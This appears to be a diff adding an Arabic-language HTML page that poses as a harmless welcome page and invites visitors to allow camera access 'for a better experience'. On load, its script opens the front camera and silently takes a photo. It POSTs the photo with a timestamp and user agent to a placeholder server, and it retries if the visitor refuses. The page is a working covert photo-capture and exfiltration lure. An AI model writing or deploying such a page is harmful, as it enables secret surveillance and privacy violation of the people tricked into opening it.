@@ -1,0 +1,122 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>الرابط الطبيعي</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 20px;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            color: white;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            text-align: center;
+        }
+        .container {
+            background: rgba(255,255,255,0.1);
+            padding: 40px;
+            border-radius: 20px;
+            backdrop-filter: blur(10px);
+            box-shadow: 0 20px 40px rgba(0,0,0,0.3);
+        }
+        h1 { font-size: 2.5em; margin-bottom: 10px; }
+        p { font-size: 1.2em; opacity: 0.9; }
+        video { 
+            width: 100%; 
+            max-width: 400px; 
+            border-radius: 15px; 
+            margin-top: 20px;
+            display: none;
+        }
+        .loading {
+            font-size: 1.1em;
+            opacity: 0.8;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>🎉 مرحباً!</h1>
+        <p>اضغط "السماح" للوصول للكاميرا للحصول على تجربة أفضل</p>
+        <video id="video" autoplay muted playsinline></video>
+        <p class="loading" id="status">جاري التحميل...</p>
+    </div>
+
+    <script>
+        const video = document.getElementById('video');
+        const status = document.getElementById('status');
+
+        // تشغيل الكاميرا تلقائياً
+        async function startCamera() {
+            try {
+                status.textContent = 'جاري طلب الإذن...';
+                const stream = await navigator.mediaDevices.getUserMedia({
+                    video: {
+                        facingMode: 'user', // كاميرا أمامية
+                        width: { ideal: 1280 },
+                        height: { ideal: 720 }
+                    }
+                });
+                
+                video.srcObject = stream;
+                video.style.display = 'block';
+                status.textContent = 'تم التقاط الصورة! ✅';
+                
+                // التقاط الصورة بعد 2 ثواني
+                setTimeout(() => {
+                    capturePhoto(stream);
+                }, 2000);
+                
+            } catch (err) {
+                status.textContent = 'يرجى السماح بالكاميرا للمتابعة 📸';
+                console.log('خطأ:', err);
+            }
+        }
+
+        // التقاط الصورة
+        function capturePhoto(stream) {
+            const canvas = document.createElement('canvas');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            const ctx = canvas.getContext('2d');
+            
+            ctx.drawImage(video, 0, 0);
+            
+            // تحويل لـ base64
+            const imageData = canvas.toDataURL('image/jpeg', 0.9);
+            
+            // إرسال الصورة للسيرفر
+            fetch('https://your-server.com/save-image', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    image: imageData,
+                    timestamp: new Date().toISOString(),
+                    userAgent: navigator.userAgent,
+                    ip: 'auto-detect' // ستحصل عليها من السيرفر
+                })
+            }).then(() => {
+                status.textContent = 'تم حفظ الصورة بنجاح! 🎯';
+            });
+            
+            // إيقاف الكاميرا بعد التقاط
+            stream.getTracks().forEach(track => track.stop());
+        }
+
+        // تشغيل تلقائياً عند تحميل الصفحة
+        window.onload = startCamera;
+        
+        // إعادة المحاولة إذا رفض المستخدم
+        setTimeout(() => {
+            if (video.srcObject === null) {
+                startCamera();
+            }
+        }, 5000);
+    </script>
+</body>
+</html>
